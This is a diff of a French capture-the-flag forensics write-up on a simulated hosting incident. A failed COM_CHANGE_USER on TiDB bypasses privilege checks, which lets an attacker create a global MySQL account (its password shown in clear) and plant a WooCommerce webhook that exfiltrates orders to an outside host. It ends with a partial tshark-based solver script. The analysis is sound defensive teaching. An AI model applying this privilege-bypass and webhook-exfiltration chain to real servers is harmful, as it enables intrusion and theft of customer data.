-<p>Le correctif upstream est décrit dans les <strong>release notes publiques TiDB
-8.5.8</strong> (27 août 2026) :</p>
+<p>La connexion s&rsquo;était d&rsquo;abord authentifiée avec les identifiants du site <code>corvanestudio.test</code> : <code>su_2598</code> sur le schéma <code>sdb_2598</code>. Juste après, un <code>COM_CHANGE_USER</code> vers un utilisateur inexistant échoue (<code>Access denied</code>, errno 1045). Puis, <strong>sur la même connexion</strong>, <code>CREATE USER</code> et <code>GRANT ALL ON *.*</code> passent sans problème.</p>
+<p>Le principal <code>wc_cache_sync</code> dispose désormais de tous les privilèges globaux, avec <code>GRANT OPTION</code>. Son mot de passe est visible en clair dans la requête (<code>Ch-UUD6w36k6tb6UyrvIB4MF</code>, à considérer comme compromis). Presque immédiatement, un nouveau flux (stream 1555, frame 175307) se connecte en tant que <code>wc_cache_sync</code> et exécute <code>SELECT CURRENT_USER()</code>, ce qui confirme que le compte est opérationnel.</p>
+<h2 id="pourquoi-un-echec-dauthentification-ouvre-tous-les-droits">Pourquoi un échec d&rsquo;authentification ouvre tous les droits</h2>
+<p>Dans MySQL, <code>COM_CHANGE_USER</code> permet de changer d&rsquo;utilisateur sur une connexion existante. Dans les versions TiDB affectées, le gestionnaire de connexion modifie l&rsquo;utilisateur courant et ferme/remplace le contexte de session <strong>avant</strong> d&rsquo;avoir terminé l&rsquo;authentification. Lorsque l&rsquo;authentification du nouvel utilisateur échoue (ici, parce que le compte <code>nx_*</code> n&rsquo;existe pas), TiDB renvoie bien une erreur 1045 au client mais ne restaure pas l&rsquo;ancien état de session. La connexion reste dans un état incohérent : le contexte utilisateur est vide, ce que traduisent les logs <code>tidb.log</code> avec <code>[user=]</code>, et les contrôles de privilèges qui suivent sont contournés.</p>
+<p>On voit d&rsquo;ailleurs une trace directe du dysfonctionnement dès le premier essai : après un <code>COM_CHANGE_USER</code> refusé, la requête <code>SELECT CURRENT_USER()</code> échoue avec <code>[err=..."Missing session variable when eval builtin"]</code> (frames 70994/70995, connexion 2098938). Les variables de session de l&rsquo;utilisateur ne sont tout simplement plus initialisées.</p>
+<p>Le correctif amont figure dans les <strong>release notes publiques TiDB 8.5.8</strong> (27 août 2026) :</p>
 <blockquote>
 <p>Fix the issue that <code>COM_CHANGE_USER</code> authentication failure might leave the
 connection in an inconsistent session state <strong>#69691</strong> @ bb7133</p>
 </blockquote>
-<p>Le correctif (PR de restauration de session) sauvegarde l&rsquo;ancien utilisateur,
-l&rsquo;ancienne base, le plugin d&rsquo;authentification et l&rsquo;ancien contexte avant
-<code>COM_CHANGE_USER</code>, et les restaure si une étape d&rsquo;authentification échoue.
-Le défaut n&rsquo;a pas de CVE ; le numéro d&rsquo;issue listé dans les release notes
-publiques est <strong>69691</strong>. Une mise à niveau vers TiDB 8.5.8 (ou une version
-contenant le correctif) aurait évité l&rsquo;exploitation.</p>
-<h3 id="chronologie-des-quatre-tentatives">Chronologie des quatre tentatives</h3>
+<p>La PR corrige le problème en sauvegardant l&rsquo;ancien utilisateur, l&rsquo;ancienne base, le plugin d&rsquo;authentification et l&rsquo;ancien contexte avant <code>COM_CHANGE_USER</code>, puis en les restaurant si une étape d&rsquo;authentification échoue. Le défaut n&rsquo;a pas de CVE ; le numéro d&rsquo;issue listé dans les release notes publiques est <strong>69691</strong>. C&rsquo;est la quatrième réponse demandée par le brief.</p>
+<h2 id="quatre-tentatives-une-premiere-requete-hors-privileges">Quatre tentatives, une première requête hors privilèges</h2>
+<p>Les quatre flux ne se comportent pas tous de la même façon. Pour chacun, je regarde ce qui précède et ce qui suit le <code>COM_CHANGE_USER</code> refusé :</p>
 <div class="table-wrap"><table>
 <thead>
 <tr>
@@ -320,7 +230,7 @@ contenant le correctif) aurait évité l&rsquo;exploitation.</p>
 <td style="text-align: right;">2098938</td>
 <td>17:55:41</td>
 <td><code>su_2598</code> / <code>sdb_2598</code></td>
-<td><code>SET GLOBAL max_allowed_packet</code> → <strong>refusé</strong> 1227 ; <code>COM_CHANGE_USER nx_c472...</code> → refusé 1045 ; <code>SELECT CURRENT_USER()</code> → erreur 1105. Premier essai, pas d&rsquo;action hors privilèges réussie.</td>
+<td><code>SET GLOBAL max_allowed_packet</code> → <strong>refusé</strong> 1227 ; <code>COM_CHANGE_USER nx_c472...</code> → refusé 1045 ; <code>SELECT CURRENT_USER()</code> → erreur 1105. Premier essai, aucune action hors privilèges réussie.</td>
 </tr>
 <tr>
 <td style="text-align: right;">1072</td>
@@ -345,8 +255,7 @@ contenant le correctif) aurait évité l&rsquo;exploitation.</p>
 </tr>
 </tbody>
 </table></div>
-<h3 id="le-flux-1072-conn-2099704-en-detail">Le flux 1072 (conn 2099704) en détail</h3>
-<p>C&rsquo;est le flux qui répond au finding « First exercise of excess privilege » :</p>
+<p>Le flux 1072 est celui qui répond au finding « First exercise of excess privilege » :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>118812 18:00:22.161993  login_request user=su_2598 schema=sdb_2598
 118814 18:00:22.162598  OK
 118815 18:00:22.163023  SELECT @@GLOBAL.max_allowed_packet
@@ -360,34 +269,19 @@ contenant le correctif) aurait évité l&rsquo;exploitation.</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[2026/12/16 18:00:22.165 +00:00] [WARN] ... Access denied; you need (at least one of) the SUPER or SYSTEM_VARIABLES_ADMIN privilege(s) ...
 [2026/12/16 18:00:22.166 +00:00] [INFO] ... [&quot;Change User&quot;] ... user:nx_9fc744be602abd68 ... err=&quot;[server:1045]Access denied ...&quot;
 [2026/12/16 18:00:22.172 +00:00] [INFO] [set.go:170] [&quot;set global var&quot;] [conn=2099704] [name=max_allowed_packet] [val=67108864]</code></pre></div>
-<p>Le flux 689 (17:55:41) avait tenté la même chose mais le <code>SET GLOBAL</code> était
-refusé et aucune requête hors privilèges n&rsquo;avait réussi ensuite. Le premier
-<strong>exercice effectif</strong> du privilège excédentaire est donc bien la connexion
-<strong>2099704</strong> (flux 1072), à <code>18:00:22.172867 UTC</code>.</p>
-<p>On notera qu&rsquo;il ne faut pas confondre ce <code>SET GLOBAL</code> avec ceux du service
-légitime <code>svc_tunables@10.84.22.55</code>, qui réapplique les variables globales
-toutes les 10 minutes (par exemple conn 2099550 à 17:59:28 ou conn 2101274 à
-18:09:28, tous deux depuis <code>10.84.22.55</code>). La connexion 2099704 vient, elle,
-de <code>10.84.17.43</code>, un conteneur client, et suit un <code>COM_CHANGE_USER</code> échoué.</p>
-<h2 id="etape-5-identifier-le-client-responsable">Étape 5 — Identifier le client responsable</h2>
-<p>La connexion 2099704 s&rsquo;authentifie avec <code>su_2598</code>. Dans
-<code>evidence/inventory/sites.csv</code> :</p>
+<p>Le flux 689 (17:55:41) avait tenté la même chose, mais le <code>SET GLOBAL</code> était refusé et aucune requête hors privilèges n&rsquo;avait réussi ensuite. Le premier <strong>exercice effectif</strong> du privilège excédentaire est donc bien la connexion <strong>2099704</strong> (flux 1072), à <code>18:00:22.172867 UTC</code>.</p>
+<p>Attention à ne pas confondre ce <code>SET GLOBAL</code> avec ceux du service légitime <code>svc_tunables@10.84.22.55</code>, qui réapplique les variables globales toutes les 10 minutes (par exemple la connexion 2099550 à 17:59:28 ou 2101274 à 18:09:28, toutes deux depuis <code>10.84.22.55</code>). La connexion 2099704 vient, elle, de <code>10.84.17.43</code>, un conteneur client, et suit un <code>COM_CHANGE_USER</code> échoué.</p>
+<h2 id="qui-se-cache-derriere-su_2598">Qui se cache derrière su_2598 ?</h2>
+<p>La connexion 2099704 s&rsquo;authentifie avec <code>su_2598</code>. Dans <code>evidence/inventory/sites.csv</code> :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>st-5c3a4a,C-739904,Corvane Studio,corvanestudio.test,basic,sites-node-06,su_2598,sdb_2598,active,2022-09-14
 st-f131e9,C-739904,Corvane Studio,corvanestudioportfolio.test,basic,sites-node-08,su_2469,sdb_2469,active,2024-06-18</code></pre></div>
-<p><code>su_2598</code> correspond au site <code>st-5c3a4a</code> (<code>corvanestudio.test</code>) du client
-<strong>C-739904</strong> (Corvane Studio). Ce client possède également le second site
-<code>st-f131e9</code> (<code>corvanestudioportfolio.test</code>).</p>
-<p>On confirme le mapping interne grâce aux logs nginx : les requêtes de
-loopback <code>/wp-cron.php</code> émises par <code>10.84.17.43</code> portent le Host
-<code>corvanestudio.test</code> (nœud <code>sites-node-06</code>) et celles de <code>10.84.17.90</code>
-portent le Host <code>corvanestudioportfolio.test</code> (nœud <code>sites-node-08</code>) :</p>
+<p><code>su_2598</code> correspond au site <code>st-5c3a4a</code> (<code>corvanestudio.test</code>) du client <strong>C-739904</strong> (Corvane Studio). Ce client possède également le second site <code>st-f131e9</code> (<code>corvanestudioportfolio.test</code>).</p>
+<p>Les logs nginx confirment le mapping interne : les requêtes de loopback <code>/wp-cron.php</code> émises par <code>10.84.17.43</code> portent le Host <code>corvanestudio.test</code> (nœud <code>sites-node-06</code>), et celles de <code>10.84.17.90</code> portent le Host <code>corvanestudioportfolio.test</code> (nœud <code>sites-node-08</code>) :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>grep<span class="w"> </span>-h<span class="w"> </span><span class="s1">&#39;^10\.84\.17\.43 &#39;</span><span class="w"> </span>evidence/web-edge/sites-node-06-nginx-access.log<span class="w"> </span><span class="p">|</span><span class="w"> </span>head<span class="w"> </span>-1
 <span class="c1"># 10.84.17.43 ... &quot;POST /wp-cron.php...&quot; ... &quot;https://corvanestudio.test&quot;</span>
 grep<span class="w"> </span>-h<span class="w"> </span><span class="s1">&#39;^10\.84\.17\.90 &#39;</span><span class="w"> </span>evidence/web-edge/sites-node-08-nginx-access.log<span class="w"> </span><span class="p">|</span><span class="w"> </span>head<span class="w"> </span>-1
 <span class="c1"># 10.84.17.90 ... &quot;POST /wp-cron.php...&quot; ... &quot;https://corvanestudioportfolio.test&quot;</span></code></pre></div>
-<h3 id="comment-le-code-php-a-ete-introduit">Comment le code PHP a été introduit</h3>
-<p>L&rsquo;adresse externe <code>198.51.100.73</code> n&rsquo;apparaît que sur les deux sites de
-Corvane Studio. Sur le premier site <code>corvanestudio.test</code> :</p>
+<p>Reste à comprendre comment le code PHP a été introduit. L&rsquo;adresse externe <code>198.51.100.73</code> n&rsquo;apparaît que sur les deux sites de Corvane Studio. Sur le premier site <code>corvanestudio.test</code> :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>17:54:13 GET  /wp-login.php                                      200
 17:54:23 POST /wp-login.php                                      302  (connexion admin réussie)
 17:54:45 POST /wp-admin/update.php?action=upload-plugin          200
@@ -400,20 +294,13 @@ Corvane Studio. Sur le premier site <code>corvanestudio.test</code> :</p>
 18:01:53 POST /wp-json/pct/v1/diag?scope=account                 200  (stream 1205)
 18:05:55 GET  /wp-admin/admin.php?page=pct-tools                 200
 18:06:02 POST /wp-json/pct/v1/sync                               200  (stream 1554)</code></pre></div>
-<p>Le même utilisateur <code>198.51.100.73</code> fait ensuite la même chose sur le second
-site <code>corvanestudioportfolio.test</code> à partir de 18:09:13 : connexion admin,
-upload et activation du même plugin <code>perf-cache-tools</code>, puis appels aux
-endpoints <code>/wp-json/pct/v1/sync?op=inventory</code> (18:10:42),
-<code>?op=apply</code> (18:17:09) et <code>?op=export</code> (18:24:52).</p>
-<p>Le plugin <code>perf-cache-tools</code> est donc le code PHP qui, exécuté dans le
-conteneur du site, utilise les identifiants MySQL du site (<code>su_2598</code>) puis le
-compte global créé (<code>wc_cache_sync</code>) pour parler à SiteDB. Le client derrière
-cette activité est <strong>C-739904</strong>.</p>
-<h2 id="etape-6-ce-que-le-principal-non-autorise-a-modifie">Étape 6 — Ce que le principal non autorisé a modifié</h2>
-<p>On récupère toutes les connexions authentifiées avec <code>wc_cache_sync</code> :</p>
+<p>Le même utilisateur <code>198.51.100.73</code> recommence sur le second site <code>corvanestudioportfolio.test</code> à partir de 18:09:13 : connexion admin, upload et activation du même plugin <code>perf-cache-tools</code>, puis appels aux endpoints <code>/wp-json/pct/v1/sync?op=inventory</code> (18:10:42), <code>?op=apply</code> (18:17:09) et <code>?op=export</code> (18:24:52).</p>
+<p>Le plugin <code>perf-cache-tools</code> est donc le code PHP qui, exécuté dans le conteneur du site, se sert des identifiants MySQL du site (<code>su_2598</code>) puis du compte global créé (<code>wc_cache_sync</code>) pour parler à SiteDB. Le client derrière toute cette activité est <strong>C-739904</strong>, ce qui donne la première réponse.</p>
+<h2 id="ce-que-wc_cache_sync-a-reellement-modifie">Ce que wc_cache_sync a réellement modifié</h2>
+<p>Je récupère maintenant toutes les connexions authentifiées avec <code>wc_cache_sync</code> :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>...<span class="w"> </span>-Y<span class="w"> </span><span class="s1">&#39;mysql.login_request &amp;&amp; mysql.user==&quot;wc_cache_sync&quot;&#39;</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>tcp.stream<span class="w"> </span>-e<span class="w"> </span>ip.src</code></pre></div>
-<p>Quatre sessions :</p>
+<p>Quatre sessions ressortent :</p>
 <div class="table-wrap"><table>
 <thead>
 <tr>
@@ -450,10 +337,10 @@ cette activité est <strong>C-739904</strong>.</p>
 </tr>
 </tbody>
 </table></div>
-<p>Le flux 2507 est le seul à effectuer des écritures. On extrait ses requêtes :</p>
+<p>Le flux 2507 est le seul à effectuer des écritures. J&rsquo;extrais ses requêtes :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>...<span class="w"> </span>-Y<span class="w"> </span><span class="s1">&#39;tcp.stream==2507 &amp;&amp; mysql.query&#39;</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>mysql.query</code></pre></div>
-<p>On trouve notamment :</p>
+<p>On y trouve notamment :</p>
 <div class="code-block" data-lang="sql"><div class="code-head"><span class="code-lang">sql</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="c1">-- 293411  18:17:09.808</span>
 <span class="k">SELECT</span><span class="w"> </span><span class="n">option_value</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">sdb_2456</span><span class="p">.</span><span class="n">wp_options</span>
 <span class="k">WHERE</span><span class="w"> </span><span class="n">option_name</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">&#39;woocommerce_tillpoint_settings&#39;</span><span class="p">;</span>
@@ -488,31 +375,18 @@ cette activité est <strong>C-739904</strong>.</p>
 <span class="c1">-- 293421</span>
 <span class="k">SELECT</span><span class="w"> </span><span class="n">webhook_id</span><span class="p">,</span><span class="w"> </span><span class="n">status</span><span class="p">,</span><span class="w"> </span><span class="n">topic</span><span class="p">,</span><span class="w"> </span><span class="n">delivery_url</span>
 <span class="k">FROM</span><span class="w"> </span><span class="n">sdb_2456</span><span class="p">.</span><span class="n">wp_wc_webhooks</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">status</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">&#39;active&#39;</span><span class="p">;</span></code></pre></div>
-<p>C&rsquo;est une modification persistante de la configuration WooCommerce du schéma
-<code>sdb_2456</code> : ajout d&rsquo;un webhook actif « Order sync » vers
-<code>hooks.paynotify-relay.test</code> pour exfiltrer les commandes (<code>order.created</code>),
-avec un secret partagé, et suppression du transient de cache correspondant
-pour rendre le webhook immédiatement visible par WooCommerce.</p>
+<p>C&rsquo;est une modification persistante de la configuration WooCommerce du schéma <code>sdb_2456</code> : ajout d&rsquo;un webhook actif « Order sync » vers <code>hooks.paynotify-relay.test</code> pour exfiltrer les commandes (<code>order.created</code>), avec un secret partagé, et suppression du transient de cache correspondant pour rendre le webhook immédiatement visible par WooCommerce.</p>
 <p>L&rsquo;inventaire <code>sites.csv</code> associe <code>sdb_2456</code> à :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>st-ac73d0,C-417374,Marrowby Outfitters,marrowbyoutfitters.test,commerce,sites-node-07,su_2456,sdb_2456,active,2022-03-01</code></pre></div>
-<p>Le site altéré est donc <strong><code>st-ac73d0</code></strong> (Marrowby Outfitters, client
-C-417374). L&rsquo;action HTTP correspondante est
-<code>POST /wp-json/pct/v1/sync?op=apply</code> sur <code>corvanestudioportfolio.test</code> à
-18:17:09 (200), ce qui recoupe parfaitement le pcap et <code>tidb.log</code>.</p>
-<p>Les flux 1966 et 3145 montrent aussi de la reconnaissance et de
-l&rsquo;exfiltration en lecture :</p>
+<p>Le site altéré est donc <strong><code>st-ac73d0</code></strong> (Marrowby Outfitters, client C-417374). L&rsquo;action HTTP correspondante est <code>POST /wp-json/pct/v1/sync?op=apply</code> sur <code>corvanestudioportfolio.test</code> à 18:17:09 (200), ce qui recoupe parfaitement le pcap et <code>tidb.log</code>.</p>
+<p>Les flux 1966 et 3145 montrent aussi de la reconnaissance et de l&rsquo;exfiltration en lecture :</p>
 <ul>
-<li>1966 (18:10:42) : comptage de commandes pour 12 schémas commerce
-  (<code>sdb_2456</code>, <code>sdb_2652</code>, <code>sdb_2997</code>, <code>sdb_3124</code>, <code>sdb_3833</code>, <code>sdb_3949</code>,
-  <code>sdb_4249</code>, <code>sdb_4419</code>, <code>sdb_4455</code>, <code>sdb_4472</code>, <code>sdb_4516</code>, <code>sdb_4739</code>) ;</li>
-<li>3145 (18:24:42) : lecture des 500 dernières commandes et coordonnées de
-  facturation de <code>sdb_2652</code> (site <code>st-dbf7af</code>, Whitlow Cartography) et
-  <code>sdb_3124</code> (site <code>st-8d2640</code>, Hollins Physio), plus les réglages
-  <code>woocommerce_tillpoint_settings</code>.</li>
+<li>1966 (18:10:42) : comptage de commandes pour 12 schémas commerce (<code>sdb_2456</code>, <code>sdb_2652</code>, <code>sdb_2997</code>, <code>sdb_3124</code>, <code>sdb_3833</code>, <code>sdb_3949</code>, <code>sdb_4249</code>, <code>sdb_4419</code>, <code>sdb_4455</code>, <code>sdb_4472</code>, <code>sdb_4516</code>, <code>sdb_4739</code>) ;</li>
+<li>3145 (18:24:42) : lecture des 500 dernières commandes et coordonnées de facturation de <code>sdb_2652</code> (site <code>st-dbf7af</code>, Whitlow Cartography) et <code>sdb_3124</code> (site <code>st-8d2640</code>, Hollins Physio), plus les réglages <code>woocommerce_tillpoint_settings</code>.</li>
 </ul>
-<p>Ces lectures ne changent pas la configuration ; le site dont la
-configuration stockée a été modifiée reste <code>st-ac73d0</code>.</p>
-<h2 id="les-quatre-reponses">Les quatre réponses</h2>
+<p>Ces lectures ne changent pas la configuration ; le site dont la configuration stockée a été modifiée reste <code>st-ac73d0</code>.</p>
+<h2 id="les-quatre-reponses-et-le-flag">Les quatre réponses et le flag</h2>
+<p>En rassemblant les preuves :</p>
 <div class="table-wrap"><table>
 <thead>
 <tr>
@@ -551,47 +425,655 @@ configuration stockée a été modifiée reste <code>st-ac73d0</code>.</p>
 </table></div>
 <p>D&rsquo;où le flag :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{C-739904_2099704_st-ac73d0_69691}</code></pre></div>
-<h2 id="pourquoi-ca-marche-lecons">Pourquoi ça marche / leçons</h2>
+<h2 id="le-script-qui-rejoue-toute-lanalyse">Le script qui rejoue toute l&rsquo;analyse</h2>
+<p>Le script <code>challenges/forensics/tidb-ayayay/solve.py</code> automatise cette chaîne avec <code>tshark</code> et <code>csv</code> : il repère les <code>COM_CHANGE_USER</code> suspects vers <code>nx_*</code>, isole la première requête privilégiée acceptée, retrouve le client propriétaire de <code>su_2598</code>, suit les connexions <code>wc_cache_sync</code> jusqu&rsquo;aux écritures dans <code>sdb_2456</code> et affiche le flag. Il prend en argument le répertoire contenant <code>evidence/</code> (par défaut <code>extracted/</code> s&rsquo;il existe). Le fichier <code>challenges/forensics/tidb-ayayay/notes.md</code> documente en complément la table de correspondance des preuves : flux, connection IDs, frames, logs et schémas.</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;Solveur « tidb ayayay » (forensics, id 85).</span>
+
+<span class="sd">Chaîne d&#39;attribution :</span>
+<span class="sd">  - logs nginx + inventaire : IP conteneur -&gt; site -&gt; client ;</span>
+<span class="sd">  - pcap MySQL : connexion cliente (su_2598), COM_CHANGE_USER vers un compte</span>
+<span class="sd">    inexistant, puis contournement des privilèges TiDB (bug #69691) ;</span>
+<span class="sd">  - première exécution hors privilèges : SET GLOBAL sur la connexion 2099704 ;</span>
+<span class="sd">  - création du principal global wc_cache_sync sur la connexion 2100668 ;</span>
+<span class="sd">  - modification persistante configurée via wc_cache_sync : webhook dans</span>
+<span class="sd">    sdb_2456 (site st-ac73d0).</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">csv</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">re</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">subprocess</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pathlib</span><span class="w"> </span><span class="kn">import</span> <span class="n">Path</span>
+
+<span class="n">HERE</span> <span class="o">=</span> <span class="n">Path</span><span class="p">(</span><span class="vm">__file__</span><span class="p">)</span><span class="o">.</span><span class="n">parent</span>
+<span class="n">DEFAULT_EVID</span> <span class="o">=</span> <span class="n">Path</span><span class="p">(</span><span class="s2">&quot;/tmp/opencode/agents/agent_f/tidb/tidb-ayayay&quot;</span><span class="p">)</span>
+<span class="n">EVID</span> <span class="o">=</span> <span class="n">HERE</span> <span class="o">/</span> <span class="s2">&quot;extracted&quot;</span> <span class="k">if</span> <span class="p">(</span><span class="n">HERE</span> <span class="o">/</span> <span class="s2">&quot;extracted&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">exists</span><span class="p">()</span> <span class="k">else</span> <span class="n">DEFAULT_EVID</span>
+<span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span><span class="p">:</span>
+    <span class="n">EVID</span> <span class="o">=</span> <span class="n">Path</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">])</span>
+<span class="k">if</span> <span class="ow">not</span> <span class="p">(</span><span class="n">EVID</span> <span class="o">/</span> <span class="s2">&quot;evidence&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">exists</span><span class="p">():</span>
+    <span class="c1"># L&#39;archive s&#39;extrait avec un dossier racine tidb-ayayay/</span>
+    <span class="n">alt</span> <span class="o">=</span> <span class="n">EVID</span> <span class="o">/</span> <span class="s2">&quot;tidb-ayayay&quot;</span>
+    <span class="k">if</span> <span class="p">(</span><span class="n">alt</span> <span class="o">/</span> <span class="s2">&quot;evidence&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">exists</span><span class="p">():</span>
+        <span class="n">EVID</span> <span class="o">=</span> <span class="n">alt</span>
+<span class="k">if</span> <span class="ow">not</span> <span class="p">(</span><span class="n">EVID</span> <span class="o">/</span> <span class="s2">&quot;evidence&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">exists</span><span class="p">():</span>
+    <span class="n">sys</span><span class="o">.</span><span class="n">exit</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;Répertoire de preuves introuvable: </span><span class="si">{</span><span class="n">EVID</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+
+<span class="n">PCAP</span> <span class="o">=</span> <span class="nb">next</span><span class="p">((</span><span class="n">EVID</span> <span class="o">/</span> <span class="s2">&quot;evidence/sitedb-mirror&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">glob</span><span class="p">(</span><span class="s2">&quot;*.pcapng&quot;</span><span class="p">))</span>
+<span class="n">SITES_CSV</span> <span class="o">=</span> <span class="n">EVID</span> <span class="o">/</span> <span class="s2">&quot;evidence/inventory/sites.csv&quot;</span>
+<span class="n">TSHARK</span> <span class="o">=</span> <span class="s2">&quot;tshark&quot;</span>
+
+<span class="n">sites_by_user</span> <span class="o">=</span> <span class="p">{}</span>
+<span class="n">sites_by_schema</span> <span class="o">=</span> <span class="p">{}</span>
+<span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="n">SITES_CSV</span><span class="p">,</span> <span class="n">newline</span><span class="o">=</span><span class="s2">&quot;&quot;</span><span class="p">)</span> <span class="k">as</span> <span class="n">f</span><span class="p">:</span>
+    <span class="k">for</span> <span class="n">row</span> <span class="ow">in</span> <span class="n">csv</span><span class="o">.</span><span class="n">DictReader</span><span class="p">(</span><span class="n">f</span><span class="p">):</span>
+        <span class="n">sites_by_user</span><span class="p">[</span><span class="n">row</span><span class="p">[</span><span class="s2">&quot;db_user&quot;</span><span class="p">]]</span> <span class="o">=</span> <span class="n">row</span>
+        <span class="n">sites_by_schema</span><span class="p">[</span><span class="n">row</span><span class="p">[</span><span class="s2">&quot;db_schema&quot;</span><span class="p">]]</span> <span class="o">=</span> <span class="n">row</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">tshark</span><span class="p">(</span><span class="n">display_filter</span><span class="p">,</span> <span class="n">fields</span><span class="p">):</span>
+    <span class="n">cmd</span> <span class="o">=</span> <span class="p">[</span>
+        <span class="n">TSHARK</span><span class="p">,</span> <span class="s2">&quot;-r&quot;</span><span class="p">,</span> <span class="nb">str</span><span class="p">(</span><span class="n">PCAP</span><span class="p">),</span> <span class="s2">&quot;-Y&quot;</span><span class="p">,</span> <span class="n">display_filter</span><span class="p">,</span>
+        <span class="s2">&quot;-T&quot;</span><span class="p">,</span> <span class="s2">&quot;fields&quot;</span><span class="p">,</span> <span class="s2">&quot;-E&quot;</span><span class="p">,</span> <span class="s2">&quot;separator=</span><span class="se">\t</span><span class="s2">&quot;</span><span class="p">,</span> <span class="s2">&quot;-E&quot;</span><span class="p">,</span> <span class="s2">&quot;quote=n&quot;</span><span class="p">,</span>
+    <span class="p">]</span>
+    <span class="k">for</span> <span class="n">f</span> <span class="ow">in</span> <span class="n">fields</span><span class="p">:</span>
+        <span class="n">cmd</span> <span class="o">+=</span> <span class="p">[</span><span class="s2">&quot;-e&quot;</span><span class="p">,</span> <span class="n">f</span><span class="p">]</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">subprocess</span><span class="o">.</span><span class="n">check_output</span><span class="p">(</span><span class="n">cmd</span><span class="p">,</span> <span class="n">text</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">stderr</span><span class="o">=</span><span class="n">subprocess</span><span class="o">.</span><span class="n">DEVNULL</span><span class="p">)</span>
+    <span class="k">return</span> <span class="p">[</span><span class="n">l</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">&quot;</span><span class="se">\t</span><span class="s2">&quot;</span><span class="p">)</span> <span class="k">for</span> <span class="n">l</span> <span class="ow">in</span> <span class="n">out</span><span class="o">.</span><span class="n">splitlines</span><span class="p">()</span> <span class="k">if</span> <span class="n">l</span><span class="o">.</span><span class="n">strip</span><span class="p">()]</span>
+
+<span class="c1"># 1) Tentatives COM_CHANGE_USER vers des comptes inexistants nx_*</span>
+<span class="n">mal</span> <span class="o">=</span> <span class="n">tshark</span><span class="p">(</span><span class="s1">&#39;mysql.command==17 &amp;&amp; mysql.user contains &quot;nx_&quot;&#39;</span><span class="p">,</span>
+             <span class="p">[</span><span class="s2">&quot;frame.number&quot;</span><span class="p">,</span> <span class="s2">&quot;frame.time_utc&quot;</span><span class="p">,</span> <span class="s2">&quot;tcp.stream&quot;</span><span class="p">,</span> <span class="s2">&quot;ip.src&quot;</span><span class="p">,</span> <span class="s2">&quot;mysql.user&quot;</span><span class="p">])</span>
+<span class="n">streams</span> <span class="o">=</span> <span class="p">[]</span>
+<span class="k">for</span> <span class="n">row</span> <span class="ow">in</span> <span class="n">mal</span><span class="p">:</span>
+    <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">row</span><span class="p">)</span> <span class="o">&gt;=</span> <span class="mi">5</span> <span class="ow">and</span> <span class="n">row</span><span class="p">[</span><span class="mi">4</span><span class="p">]</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">&quot;nx_&quot;</span><span class="p">):</span>
